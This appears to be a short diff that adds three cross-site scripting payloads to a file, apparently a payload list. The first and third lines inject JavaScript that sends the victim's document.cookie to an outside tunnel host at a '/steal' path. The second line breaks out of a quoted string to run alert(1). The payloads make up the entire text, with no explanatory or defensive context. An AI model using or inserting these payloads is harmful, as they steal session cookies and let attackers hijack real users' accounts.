@@ -1,0 +1,3 @@
+<script>fetch("https://unks.loca.lt/steal?cookie="+document.cookie);</script>
+"});alert(1);//
+");fetch("https://unks.loca.lt/steal?cookie="+document.cookie);//
